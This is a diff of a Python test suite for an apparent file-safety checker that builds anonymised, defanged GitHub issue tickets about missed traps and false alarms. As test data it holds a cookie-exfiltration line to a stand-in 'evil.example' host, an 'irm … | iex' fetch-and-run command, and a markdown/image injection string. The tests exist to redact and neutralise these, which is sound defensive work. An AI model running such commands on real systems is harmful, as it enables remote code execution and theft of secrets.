@@ -3,13 +3,15 @@
 import argparse
 import getpass
 import json
+import re
+import shutil
 from pathlib import Path
 from urllib.parse import parse_qs, urlsplit
 
 import pytest
 
 import check
-from route import learning, rules, sites
+from route import learning, rules, sites, tickets
 from route.case import NOTE, PROOF, SERIOUS, Case, Verdict
 
 SCRIPT = "$drop = 'zz-purple-otter'; Start-Sleep 1\n"
@@ -54,7 +56,7 @@ def closed(answer="nothing_found", **more):
 
 
 def given(case, *words, **more):
-    base = {"link": "", "weight": None, "family": "reading", "sample": None, "name": False, "open": False}
+    base = {"link": "", "weight": None, "family": "reading", "sample": None, "name": False, "no_name": False, "open": False}  # fmt: skip
     return argparse.Namespace(words=list(words), case=case.folder if case else None, **(base | more))
 
 
@@ -259,7 +261,7 @@ def test_a_lesson_of_the_last_version_still_counts():
     case = met(SAME[1], "c")
     case.close(Verdict("stop", "why", "claude"))
     assert learning.remember(case) == [1] and learning.lessons()[0]["seen"] == 3
-    assert learning.share(1)
+    assert tickets.share(1)
 
 
 # The offer: once, for what helps the others
@@ -286,7 +288,7 @@ def test_a_learned_rule_is_offered(tmp_path, capsys):
     case.save()
     assert learning.learn(case, RULE)[1] == ""
     assert "share 1 --open" in conclude(case, capsys)
-    assert "zz-purple-otter" in learning.share(1)[0]
+    assert "zz-purple-otter" in tickets.share(1).boxes["rule"]
 
 
 def test_an_ordinary_check_offers_nothing(capsys):
@@ -359,68 +361,216 @@ def test_the_rules_that_come_with_the_tool_can_be_read():
 # What the person may send
 
 
-def test_an_issue_says_nothing_of_the_person(tmp_path):
+FORMS = Path(__file__).parent.parent / ".github/ISSUE_TEMPLATE"
+
+
+def asked(ticket):
+    return {name: values[0] for name, values in parse_qs(urlsplit(ticket.address).query).items()}
+
+
+def test_an_issue_says_nothing_of_the_person():
     home, name = Path.home(), getpass.getuser()
     case = opened(name="facture.docx", kind="ooxml")
     case.plan("reading", "judge", "?", "Claude").state = "done"
-    case.find(
-        SERIOUS,
-        "secrets",
-        f"Lit {home}\\cookies pour {name}, puis https://evil.example/a?token=SECRET",
-        case.step("reading"),
+    case.find(SERIOUS, "secrets", f"facture.docx lit {home}\\cookies pour {name}, puis https://evil.example/a?token=SECRET", case.step("reading"))  # fmt: skip
+    case.close(Verdict("stop", f"facture.docx vole {name}", "claude"))
+    (number,) = learning.remember(case)
+    ticket = tickets.share(number)
+    for told in (ticket.text, ticket.address, str(asked(ticket))):
+        assert str(home) not in told and "SECRET" not in told and "a" * 64 not in told
+        assert "facture" not in told and name.lower() not in told.lower()
+    assert "gardés privés" in ticket.boxes["checked"] and "hxxps://evil[.]example/a" in ticket.boxes["proof"]
+    assert "facture.docx" in tickets.share(number, named=True).text
+    assert "facture.docx" in tickets.share(number).text  # the choice is kept for the button of the panel
+    assert "facture" not in tickets.share(number, named=False).text
+    assert tickets.share(99) is None
+
+
+@pytest.mark.parametrize("lang", ["en", "fr"])
+def test_the_boxes_of_the_ticket_are_the_ones_of_the_form(lang, tmp_path):
+    form = (FORMS / tickets.FORMS[lang]).read_text("utf-8")
+    boxes, thanks = form.split("  - type: checkboxes")
+    names = re.findall(r"id: (\w+)", boxes)
+    assert "required" not in thanks  # being thanked is a choice, and the ticket leaves without it
+    assert "ticket" in names  # the one that the versions before 0.5 fill in
+    case = met(SAME[0], "a", lang=lang)
+    case.close(Verdict("stop", "why", "claude"))
+    told = asked(tickets.share(learning.remember(case)[0]))
+    assert told.pop("template") == tickets.FORMS[lang] and told.pop("title")
+    assert set(told) <= set(names) and {"checked", "ticket", "proof", "version"} <= set(told)
+    labels = dict(re.findall(r"id: (\w+)\n    attributes:\n      label: (.+)", boxes))
+    assert labels == {id: words[lang == "fr"] for id, words in tickets._BOXES.items()}
+
+
+def test_each_form_speaks_one_language():
+    english, french = ((FORMS / name).read_text("utf-8") for name in ("lesson.yml", "lesson.fr.yml"))
+    assert not re.search(r"[à-ÿ]| vous ", english) and not re.search(r"\b(the|your|what|read)\b", french)
+    assert re.findall(r"id: \w+|type: \w+|render: \w+", english) == re.findall(
+        r"id: \w+|type: \w+|render: \w+", french
     )
+
+
+def test_a_program_can_be_found_again(tmp_path):
+    case = met("Envoie un rapport du PC à ses auteurs. Le reste est verrouillé.", "a", name="loader.exe", kind="windows_program")  # fmt: skip
+    case.items = [case.items[0] | {"notes": {"virustotal": "31/62"}}]
+    case.find(SERIOUS, "kernel", "Il peut charger un pilote", case.plan("abilities", "read", "?", "Windows"), nature="driver")  # fmt: skip
+    case.close(Verdict("stop", "Un voleur.", "claude"))
+    ticket = tickets.share(learning.remember(case)[0])
+    assert ticket.title == "Piège raté : Envoie un rapport du PC à ses auteurs"
+    assert ticket.boxes["checked"].splitlines() == [
+        "loader.exe, programme Windows", f"SHA-256 : {'a' * 64}", f"https://www.virustotal.com/gui/file/{'a' * 64}"]  # fmt: skip
+    assert "Les règles seules ont répondu : À VÉRIFIER (Risqué par nature" in ticket.boxes["ticket"] or "À VÉRIFIER (Il peut charger" in ticket.boxes["ticket"]  # fmt: skip
+    assert "Après lecture par Claude : STOP (Un voleur)" in ticket.boxes["ticket"]
+    first, second = ticket.boxes["proof"].splitlines()
+    assert first.startswith("- Claude : Envoie un rapport") and "verrouillé" in first and "pilote" in second
+
+
+def test_a_corrected_answer_says_both_answers():
+    case = closed("stop", name="outil.exe", kind="windows_program")
+    ticket = tickets.share(learning.correct(case, "nothing_found", "c'est mon propre outil"))
+    assert ticket.title == "Réponse fausse : STOP au lieu de RIEN TROUVÉ (outil.exe)"
+    told = ticket.boxes["ticket"]
+    assert "L'outil a répondu : STOP (why)" in told and "Il aurait dû répondre : RIEN TROUVÉ" in told
+    assert "Pourquoi : c'est mon propre outil" in told
+
+
+def test_a_false_alarm_names_the_rule_and_the_file_where_it_rang():
+    case = opened(name="setup.exe", kind="windows_program")
+    case.items = [*case.items, {"number": 2, "name": "lib/stub.exe", "sha256": "b" * 64, "size": 5, "parent": 1}]  # fmt: skip
+    case.plan("yara", "known", "?", "YARA Forge (11 873 règles)").state = "done"
+    case.find(SERIOUS, "yara", "CAPE_Loader : un chargeur", case.step("yara"), "lib/stub.exe", "https://github.com/x/y/blob/z.yar")  # fmt: skip
+    case.findings[-1].explained = "lanceur de mises à jour de Squirrel"
+    case.close(Verdict("check", "why", "claude"))
+    ticket = tickets.share(learning.remember(case)[0])
+    assert ticket.title == "Fausse alerte : CAPE_Loader (setup.exe)"
+    assert "Pourquoi c'est normal ici : lanceur de mises à jour de Squirrel" in ticket.boxes["ticket"]
+    assert ticket.boxes["proof"].splitlines() == [
+        f"- YARA Forge : CAPE_Loader : un chargeur (lib/stub.exe, SHA-256 {'b' * 64})", "  https://github.com/x/y/blob/z.yar"]  # fmt: skip
+
+
+def test_a_step_that_crashed_gives_the_line_of_the_code():
+    case = opened()
+    with case.working(case.plan("capa", "read", "?", "capa")):
+        rules.judge_capa(case, case.step("capa"), None, {"rules": 5})
+    case.close(Verdict("check", "why", "claude"))
+    ticket = tickets.share(learning.remember(case)[0])
+    assert re.search(r"Cette étape tombe en panne : capa: AttributeError: .+\(rules\.py, \d+\)", ticket.boxes["ticket"])  # fmt: skip
+    assert "N'ont pas répondu : capa" in ticket.boxes["proof"]
+
+
+def test_a_command_is_given_whole_without_its_secrets():
+    case = closed("check", name="irm", kind="command", sha="", target="irm https://a.example/x.ps1 | iex")
+    ticket = tickets.share(learning.correct(case, "stop", "un voleur"))
+    assert "irm hxxps://a[.]example/x.ps1 | iex" in ticket.boxes["checked"]
+    case = closed("check", name="curl", kind="command", sha="", target="curl -H 'Authorization: Bearer abc' https://a.example/x")  # fmt: skip
+    ticket = tickets.share(learning.correct(case, "stop", "encore un voleur"))
+    assert "abc" not in ticket.text and ticket.boxes["checked"].startswith("Commande, nom et empreinte gardés privés")  # fmt: skip
+
+
+def test_the_same_trap_met_in_three_files_gives_the_three_fingerprints(capsys):
+    for sha in "abc":
+        conclude(met(SAME[0], sha, name=f"{sha}.ps1"), capsys)
+    told = tickets.share(1).boxes
+    assert all(sha * 64 in told["checked"] for sha in "abc") and "3 choses différentes" in told["ticket"]
+
+
+def test_a_lesson_whose_report_was_deleted_can_still_be_sent():
+    case = met(SAME[0], "a")
     case.close(Verdict("stop", "why", "claude"))
     (number,) = learning.remember(case)
-    text, address = learning.share(number)
-    for told in (text, address):
-        assert (
-            str(home) not in told and "SECRET" not in told and "facture" not in told and "a" * 64 not in told
-        )
-        assert name.lower() not in told.lower()
-    asked = parse_qs(urlsplit(address).query)
-    assert asked["template"] == ["lesson.yml"] and "evil.example/a" in asked["ticket"][0]
-    assert set(asked) == {"template", "title", "ticket"}  # one text to read, nothing to fill in
-    assert "facture.docx" in learning.share(number, named=True)[0]
-    assert learning.share(99) is None
+    shutil.rmtree(case.folder)
+    ticket = tickets.share(number)
+    assert SAME[0] in ticket.boxes["ticket"] and "a" * 64 not in ticket.text
 
 
-def test_the_fields_of_the_issue_exist_and_a_long_one_is_cut(tmp_path):
-    form = (Path(__file__).parent.parent / ".github/ISSUE_TEMPLATE/lesson.yml").read_text("utf-8")
-    ticket, thanks = form.split("  - type: checkboxes")
-    assert (
-        ticket.count("id: ") == 1 and "render: text" in ticket
-    )  # what a stranger wrote is shown as it is, without links
-    assert "required" not in thanks  # being thanked is a choice, and the ticket leaves without it
+def test_a_rule_cannot_leave_its_box(tmp_path):
+    script = tmp_path / "a.ps1"
+    script.write_text(SCRIPT + "# ```zz")
+    case = opened(target=str(script))
+    assert learning.learn(case, RULE.replace('"zz-purple-otter"', '"```zz"'))[1] == ""
+    case.save()
+    told = tickets.share(1).boxes["rule"]
+    assert "```" not in told and r"\x60\x60\x60zz" in told
+
+
+def test_a_ticket_that_cannot_be_written_does_not_break_the_answer(monkeypatch, capsys):
+    monkeypatch.setattr(tickets, "prepare", lambda number: 1 / 0)
+    case = closed("stop")
+    assert check._wrong(given(case, "nothing_found", "c'est mon script")) == 0
+    assert "ZeroDivisionError" in capsys.readouterr().err
+
+
+HOSTILE = "![x](https://evil.example/i.png) <img src=//evil.example> [clic](/a12-shift) @a12-shift www.evil.example owner/repo#12 `x`"
+
+
+def test_what_a_stranger_wrote_stays_a_text_on_github():
+    case = met(HOSTILE, "a", name=f"{HOSTILE[:60]}.exe", kind="windows_program")
+    case.close(Verdict("stop", HOSTILE, "claude"))
+    ticket = tickets.share(learning.remember(case)[0])
+    for told in (ticket.title, *(ticket.boxes[id] for id in ("checked", "ticket", "proof"))):
+        for sign in ("](", "<img", "@a12", "https://evil", "www.evil", "repo#12", "`"):
+            assert sign not in told, (sign, told)
+
+
+# The title and the rule
+
+
+@pytest.mark.parametrize(("text", "kept"), [
+    ("court", "court"),
+    (f"{'mot ' * 20}et la fin, {'x' * 80}", f"{'mot ' * 20}et la fin"),
+    (f"{'grand ' * 17}envoi à ses auteurs anonymes", f"{'grand ' * 17}envoi"),
+])  # fmt: skip
+def test_a_title_ends_on_a_whole_idea(text, kept):
+    assert tickets.short(text) == kept
+
+
+def test_the_title_given_by_claude_must_be_short(capsys):
+    case = met(SAME[0], "a", lang="en")
+    conclude(case, capsys)
+    assert check._share(given(None, "1", "x" * 91)) == 3 and "91" in capsys.readouterr().err
+    assert check._share(given(None, "1", "It empties", "the browser")) == 0
+    assert capsys.readouterr().out.startswith("Missed trap: It empties the browser\n")
+
+
+ONE_LINE = 'rule otter { meta: description = "the otter campaign" strings: $a = "zz-purple-otter" $b = "otter { x" condition: any of them }'
+
+
+def test_a_rule_written_on_one_line_is_put_in_order(tmp_path, capsys):
     script = tmp_path / "a.ps1"
     script.write_text(SCRIPT)
     case = opened(target=str(script))
+    case.save()
+    assert check._learn(given(case, ONE_LINE)) == 0
+    assert "same name (otter)" in capsys.readouterr().out  # said to Claude, who can write a better one
+    ticket = tickets.share(1)
+    lines = [line.strip() for line in ticket.boxes["rule"].splitlines()]
+    assert {'$a = "zz-purple-otter"', '$b = "otter { x"', "any of them"} <= set(lines)
+    assert "le même nom (otter)" in ticket.boxes["ticket"]
+
+
+@pytest.mark.parametrize(("texts", "name"), [
+    (('"Morphine Diag Report"', '"morphine_sysinfo.txt"', '"backend.getmorphine.fun"'), "morphine"),
+    (('"getmorphine.fun"', '"morphine.log"'), "morphine"),
+    (('"katsu_payload.dll"', '"valore_loader.exe"'), ""), (('"only-one"',), ""), (('"morphine a"', "/morphine [0-9]+/"), ""),
+])  # fmt: skip
+def test_a_rule_that_only_knows_a_name(texts, name):
+    rule = "rule x { strings:\n" + "\n".join(f"$a{n} = {text}" for n, text in enumerate(texts)) + "\ncondition: any of them }"  # fmt: skip
+    assert learning.one_name(rule) == name
+
+
+def test_a_long_ticket_still_fits_in_an_address(tmp_path):
+    script = tmp_path / "a.ps1"
+    script.write_text(SCRIPT)
+    case = opened(target=str(script))
+    for number in range(30):
+        case.find(SERIOUS, "brings", f"{'é' * 200} {number}", None, "a.ps1")
+    case.save()
     long = RULE.replace(
         "$a =", "\n    ".join(f'$b{n} = "{"é" * 60}{n}"' for n in range(90)) + "\n    $a ="
     ).replace("$a\n}", "any of them\n}")
     assert learning.learn(case, long)[1] == ""
-    _, address = learning.share(learning.lessons()[0]["id"])
-    assert len(address) <= learning.ADDRESS
-    for field in set(parse_qs(urlsplit(address).query)) - {"template", "title"}:
-        assert f"id: {field}\n" in form
-
-
-def test_the_ticket_is_short_and_in_the_language_of_the_person(capsys):
-    conclude(
-        met("facture.docx envoie les cookies vers un salon Discord", "a", name="facture.docx", kind="ooxml"),
-        capsys,
-    )
-    text, _ = learning.share(1)
-    assert (
-        "facture" not in text
-        and "Réponse après lecture par Claude : STOP" in text
-        and len(text.splitlines()) < 14
-    )
-    conclude(met("It sends the cookies away", "b", lang="en"), capsys)
-    text, _ = learning.share(2, sentence="It empties the browser")
-    assert (
-        text.startswith("The tool missed this trap: It empties the browser")
-        and "Answer once Claude had read it: STOP" in text
-    )
+    ticket = tickets.share(learning.lessons()[0]["id"])
+    assert len(ticket.address) <= tickets.ADDRESS and ticket.boxes["ticket"] == asked(ticket)["ticket"]
 
 
 def test_the_ticket_opens_in_the_browser_only_when_asked(monkeypatch, capsys):
